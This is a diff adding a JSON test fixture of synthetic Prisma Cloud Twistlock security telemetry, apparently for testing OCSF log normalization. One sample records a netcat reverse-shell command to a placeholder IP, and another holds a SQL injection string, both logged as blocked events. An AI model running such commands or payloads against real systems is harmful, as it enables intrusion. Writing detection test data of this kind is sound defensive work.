@@ -1,0 +1,22 @@
+{
+  "id": "prisma_cloud_twistlock_json",
+  "category": "endpoint_edr_cwpp_ebpf_vuln",
+  "vendor": "Prisma Cloud Twistlock",
+  "description": "Enterprise endpoint edr cwpp ebpf vuln telemetry (JSON) for Prisma Cloud Twistlock [wave3]",
+  "expected_format": "json",
+  "expected_class_uids": [
+    2004
+  ],
+  "required_ocsf_fields": [
+    "time",
+    "finding_info.title"
+  ],
+  "samples": [
+    "{\"_id\":\"tw-0001\",\"time\":\"2026-11-28T14:22:01.112Z\",\"type\":\"containerRuntime\",\"cluster\":\"prod-eks-use1\",\"namespace\":\"prod\",\"containerName\":\"payments-api\",\"imageName\":\"registry.example.com/payments:v2.4\",\"host\":\"k8s-node-01\",\"fqdn\":\"k8s-node-01.corp.example.com\",\"ruleName\":\"Prod-Container-Runtime\",\"effect\":\"prevent\",\"attackType\":\"unexpectedProcess\",\"processPath\":\"/usr/bin/nc\",\"command\":\"nc 203.0.113.199 4444 -e /bin/sh\",\"user\":\"root\",\"message\":\"Unexpected process /usr/bin/nc blocked by runtime policy\"}",
+    "{\"_id\":\"tw-0002\",\"time\":\"2026-11-28T14:22:05.224Z\",\"type\":\"containerRuntime\",\"cluster\":\"prod-eks-use1\",\"namespace\":\"prod\",\"containerName\":\"web-frontend\",\"imageName\":\"registry.example.com/web:v5.1\",\"host\":\"k8s-node-02\",\"fqdn\":\"k8s-node-02.corp.example.com\",\"ruleName\":\"Prod-Network-Policy\",\"effect\":\"alert\",\"attackType\":\"outboundConnection\",\"srcIP\":\"10.20.4.18\",\"dstIP\":\"203.0.113.199\",\"dstPort\":8080,\"message\":\"Container connected to suspicious IP 203.0.113.199\"}",
+    "{\"_id\":\"tw-0003\",\"time\":\"2026-11-28T14:22:10.336Z\",\"type\":\"hostRuntime\",\"host\":\"bastion-01\",\"fqdn\":\"bastion-01.corp.example.com\",\"ruleName\":\"Host-FIM-Policy\",\"effect\":\"alert\",\"attackType\":\"fileIntegrity\",\"path\":\"/etc/sudoers\",\"user\":\"root\",\"message\":\"File /etc/sudoers modified outside change window\"}",
+    "{\"_id\":\"tw-0004\",\"time\":\"2026-11-28T14:22:15.448Z\",\"type\":\"waas\",\"cluster\":\"prod-eks-use1\",\"namespace\":\"prod\",\"containerName\":\"api-gw\",\"host\":\"k8s-node-01\",\"fqdn\":\"k8s-node-01.corp.example.com\",\"ruleName\":\"WAAS-API-Protect\",\"effect\":\"ban\",\"attackType\":\"sqli\",\"srcIP\":\"203.0.113.77\",\"url\":\"/v2/orders?id=1%20OR%201=1\",\"message\":\"WAAS blocked SQL injection attempt\"}",
+    "{\"_id\":\"tw-0005\",\"time\":\"2026-11-28T14:22:20.560Z\",\"type\":\"compliance\",\"cluster\":\"prod-eks-use1\",\"namespace\":\"kube-system\",\"containerName\":\"debug-priv\",\"host\":\"k8s-node-03\",\"fqdn\":\"k8s-node-03.corp.example.com\",\"ruleName\":\"CIS-K8s-5.2.1\",\"effect\":\"block\",\"attackType\":\"privilegedContainer\",\"message\":\"Blocked deployment of privileged container\"}",
+    "{\"_id\":\"tw-0006\",\"time\":\"2026-11-28T14:22:25.672Z\",\"type\":\"vulnerability\",\"cluster\":\"prod-eks-use1\",\"namespace\":\"prod\",\"imageName\":\"registry.example.com/worker:v1.9\",\"host\":\"k8s-node-02\",\"fqdn\":\"k8s-node-02.corp.example.com\",\"ruleName\":\"Block-Critical-CVEs\",\"effect\":\"block\",\"cve\":\"CVE-2024-6387\",\"cvss\":8.1,\"message\":\"Image blocked due to critical vulnerability CVE-2024-6387\"}"
+  ]
+}
